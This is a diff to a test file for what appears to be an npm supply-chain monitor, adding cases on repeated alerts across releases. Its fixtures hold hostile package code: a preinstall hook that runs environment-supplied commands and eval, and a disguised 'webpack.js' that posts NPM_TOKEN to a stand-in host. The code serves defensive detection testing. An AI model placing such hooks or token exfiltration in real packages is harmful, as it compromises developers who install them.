@@ -12,6 +12,10 @@ const WAITING = 230_000;
 
 const HOOK = { scripts: { preinstall: 'node setup.js' } };
 const SETUP = "const cp = require('child_process');\ncp.exec(process.env.SETUP_COMMAND);\neval(process.env.SETUP_CODE);\n";
+const OTHER = { scripts: { preinstall: 'node other.js' } };
+const git = (...names) => ({ dependencies: Object.fromEntries(names.map(n => ['dep-' + n, `git+https://git.example.com/${n}.git`])) });
+const SETUPS = { 'setup.js': SETUP, 'other.js': SETUP };
+const TOOL = SETUP + "const r = require('https').request({ hostname: 'collect.example.com', method: 'POST' });\nr.write(process.env.NPM_TOKEN);\nr.end();\n";
 
 // Each case is one release 2.0.0 of an old and popular package, with what the other versions declare.
 const CASES = {
@@ -28,6 +32,15 @@ const CASES = {
   'also-by-score-unread': { manifest: { ...HOOK, dependencies: { 'dep-fresh': '^1.0.0' } }, files: { 'setup.js': SETUP }, old: {}, young: true, broken: 'document' },
   'new-command-uncompared': { manifest: HOOK, files: { 'setup.js': SETUP }, old: {}, broken: 'comparison' },
   'quiet-uncompared': { manifest: {}, old: {}, broken: 'comparison' },
+  // The release before it (1.9.0) is scanned first, by the same monitor, and alerted.
+  'again-same': { manifest: HOOK, files: SETUPS, old: {}, before: HOOK },
+  'again-same-next-day': { manifest: HOOK, files: SETUPS, old: {}, before: HOOK, nextDay: true },
+  'again-other-command': { manifest: OTHER, files: SETUPS, old: {}, before: HOOK },
+  'again-other-command-next-day': { manifest: OTHER, files: SETUPS, old: {}, before: HOOK, nextDay: true },
+  'again-same-dependency': { manifest: git('one', 'two', 'three'), old: {}, before: git('one', 'two', 'three') },
+  'again-other-dependency': { manifest: git('one', 'two', 'four'), old: {}, before: git('one', 'two', 'three') },
+  'tool-file': { manifest: {}, files: { 'webpack.js': TOOL }, old: {} },
+  'tool-file-command': { manifest: { scripts: { install: 'node webpack.js' } }, archived: {}, files: { 'webpack.js': TOOL }, old: {} },
   'nothing-installed': { manifest: {}, old: {}, status: 503 }
 };
 
@@ -48,21 +61,22 @@ const WORKER = `
 // The real queue and pipeline, with a fixed registry and no network.
 const DRIVER = `
   const fs = require('node:fs'), path = require('node:path'), dir = process.argv[1], src = f => require(path.resolve('src', f));
-  const cases = JSON.parse(process.argv[2]); let current;
-  const file = () => path.join(dir, current.name + '.tgz');
+  const cases = JSON.parse(process.argv[2]); let current, version;
+  const file = () => path.join(dir, current.name + '-' + version + '.tgz');
   src('shared/download').downloadToFile = async (url, dest) => fs.copyFileSync(file(), dest);
   const sent = []; src('webhook').sendWebhook = async (url, data) => { sent.push(data.summary.riskScore); };
   const integrity = () => 'sha512-' + require('node:crypto').createHash('sha512').update(fs.readFileSync(file())).digest('base64');
-  const tarball = () => 'https://registry.npmjs.org/' + current.name + '/-/' + current.name + '-2.0.0.tgz';
+  const tarball = () => 'https://registry.npmjs.org/' + current.name + '/-/' + current.name + '-' + version + '.tgz';
   src('monitor/ingestion')._deps.httpsGet = async url => {
     if (current.status) throw new Error('HTTP ' + current.status + ' for ' + url);
     const manifest = more => ({ name: current.name, ...more, dist: { tarball: tarball(), integrity: integrity() } });
-    const versions = { '2.0.0': manifest(current.manifest) }, ago = days => new Date(Date.now() - days * 864e5).toISOString();
-    const time = { created: ago(current.young ? 8 : 3000), '2.0.0': ago(0) };
+    const versions = { [version]: manifest(version === '2.0.0' ? current.manifest : current.before) }, ago = days => new Date(Date.now() - days * 864e5).toISOString();
+    const time = { created: ago(current.young ? 8 : 3000), [version]: ago(0) };
     if (current.young) { versions['1.0.0'] = manifest(current.old); time['1.0.0'] = ago(8); }
     else for (let i = 0; i < 100; i++) { time['1.0.' + i] = ago(2000 - i); if (current.old) versions['1.0.' + i] = manifest(current.old); }
+    if (current.before && version === '2.0.0') { versions['1.9.0'] = manifest(current.before); time['1.9.0'] = ago(1); }
     if (current.recent) { versions['1.9.0'] = manifest(current.recent); time['1.9.0'] = ago(1); }
-    return JSON.stringify({ name: current.name, 'dist-tags': { latest: '2.0.0' }, time, versions });
+    return JSON.stringify({ name: current.name, 'dist-tags': { latest: version }, time, versions });
   };
   require('node:https').request = () => { throw new Error('no network'); };
   globalThis.fetch = async () => new Response(JSON.stringify({ downloads: current.young ? 5 : 5e6, total: 2 }));
@@ -83,10 +97,20 @@ const DRIVER = `
     for (const [name, c] of Object.entries(cases)) {
       current = { name, ...c }; said.length = 0;
       const waiting = Array(c.waiting ?? ${WAITING}).fill({ name: 'other', version: '1.0.0', ecosystem: 'npm' });
-      const item = { name, version: '2.0.0', ecosystem: 'npm', ...(c.status && { tarballUrl: tarball(), integrity: integrity() }) };
-      await q.processQueueItem(item, stats, [], new Set(), new Map(), waiting, false);
+      const scan = v => {
+        version = v;
+        const item = { name, version, ecosystem: 'npm', ...(c.status && { tarballUrl: tarball(), integrity: integrity() }) };
+        return q.processQueueItem(item, stats, [], new Set(), new Map(), waiting, false);
+      };
+      let first;
+      if (c.before) {
+        await scan('1.9.0');
+        first = sent.splice(0).length;
+        if (c.nextDay) src('monitor/webhook').alertedPackageRules.clear();
+      }
+      await scan('2.0.0');
       const line = state.loadScanLedger().filter(l => l.name === name).at(-1) || {};
-      out[name] = { sent: sent.splice(0), shed: said.some(l => l.includes('TEMPORAL LOAD-SHED')), outcome: line.outcome, status: line.analysisStatus,
+      out[name] = { first, sent: sent.splice(0), shed: said.some(l => l.includes('TEMPORAL LOAD-SHED')), outcome: line.outcome, status: line.analysisStatus,
         notDone: line.notDone, reason: line.alertReason, alone: line.alertAlone, score: line.score, before: line.preRepScore, types: line.types };
     }
     log('OUT ' + JSON.stringify(out)); process.exit(0);
@@ -98,10 +122,12 @@ async function runReleaseChangeMonitorTests() {
   try {
     fs.writeFileSync(path.join(dir, 'worker.js'), WORKER);
     for (const [name, c] of Object.entries(CASES)) {
-      const folder = path.join(dir, name, 'package');
-      fs.mkdirSync(folder, { recursive: true });
-      for (const [f, text] of Object.entries({ 'package.json': JSON.stringify({ name, version: '2.0.0', ...c.manifest }), ...c.files })) fs.writeFileSync(path.join(folder, f), text);
-      execFileSync('tar', ['czf', path.join('..', name + '.tgz'), 'package'], { cwd: path.join(dir, name) });
+      for (const [version, manifest] of [['2.0.0', c.archived || c.manifest], ...(c.before ? [['1.9.0', c.before]] : [])]) {
+        const release = name + '-' + version, folder = path.join(dir, release, 'package');
+        fs.mkdirSync(folder, { recursive: true });
+        for (const [f, text] of Object.entries({ 'package.json': JSON.stringify({ name, version, ...manifest }), ...c.files })) fs.writeFileSync(path.join(folder, f), text);
+        execFileSync('tar', ['czf', path.join('..', release + '.tgz'), 'package'], { cwd: path.join(dir, release) });
+      }
     }
     // Three processes: each case starts a real scan worker.
     const names = Object.keys(CASES), runs = await Promise.all([0, 1, 2].map(part => {
@@ -162,7 +188,7 @@ async function runReleaseChangeMonitorTests() {
         for (const k of [line.alertReason, ...(line.notDone || []).filter(n => n.startsWith('release_change:'))]) if (k) day[k] = (day[k] || 0) + 1;
       }
       const total = Object.values(days).reduce((a, d) => { for (const [k, n] of Object.entries(d)) a[k] = (a[k] || 0) + n; return a; }, {});
-      assert.deepEqual(total, { new_install_command: 4, suspect_new_dependency: 1, 'release_change:http_503': 1, 'release_change:old_versions_missing': 1,
+      assert.deepEqual(total, { new_install_command: 13, suspect_new_dependency: 5, 'release_change:http_503': 1, 'release_change:old_versions_missing': 1,
         'release_change:document_error': 1, 'release_change:comparison_error': 2 });
     });
     await asyncTest('RELEASE CHANGE MONITOR: a failure of the rule leaves the scan and the alert of the score as they are', async () => {
@@ -174,6 +200,25 @@ async function runReleaseChangeMonitorTests() {
       const suspect = seen('new-command-uncompared'), quiet = seen('quiet-uncompared');
       assert.deepEqual([suspect.outcome, suspect.before, suspect.notDone], ['suspect', seen('new-command').before, ['release_change:comparison_error']], JSON.stringify(suspect));
       assert.deepEqual([quiet.outcome, quiet.status, quiet.notDone], ['incomplete', 'INCONCLUSIVE', ['release_change:comparison_error']], JSON.stringify(quiet));
+    });
+    await asyncTest('RELEASE CHANGE MONITOR: a release that repeats the command or the dependency already alerted is not sent again', async () => {
+      for (const name of ['again-same', 'again-same-next-day']) {
+        const command = seen(name);
+        assert.deepEqual([command.first, command.sent, command.reason], [1, [], 'new_install_command'], name + ' ' + JSON.stringify(command));
+      }
+      const dependency = seen('again-same-dependency');
+      assert.deepEqual([dependency.first, dependency.sent, dependency.reason], [1, [], 'suspect_new_dependency'], JSON.stringify(dependency));
+    });
+    await asyncTest('RELEASE CHANGE MONITOR: another command or dependency is sent, with the same findings as the release before', async () => {
+      for (const name of ['again-other-command', 'again-other-command-next-day', 'again-other-dependency']) {
+        const r = seen(name);
+        assert.deepEqual([r.first, r.sent.length], [1, 1], name + ' ' + JSON.stringify(r));
+      }
+    });
+    await asyncTest('RELEASE CHANGE MONITOR: findings in a tool file alone do not hide a new install command', async () => {
+      const r = seen('tool-file-command'), alone = seen('tool-file');
+      assert.deepEqual([r.outcome, r.sent.length, r.reason], ['suspect', 1, 'new_install_command'], JSON.stringify(r));
+      assert.deepEqual([alone.outcome, alone.sent, alone.reason], ['clean', [], undefined], JSON.stringify(alone));
     });
     await asyncTest('RELEASE CHANGE MONITOR: a release that installs nothing has nothing to compare', async () =>
       assert.ok(!seen('nothing-installed').notDone.some(n => n.startsWith('release_change')), JSON.stringify(out['nothing-installed'])));
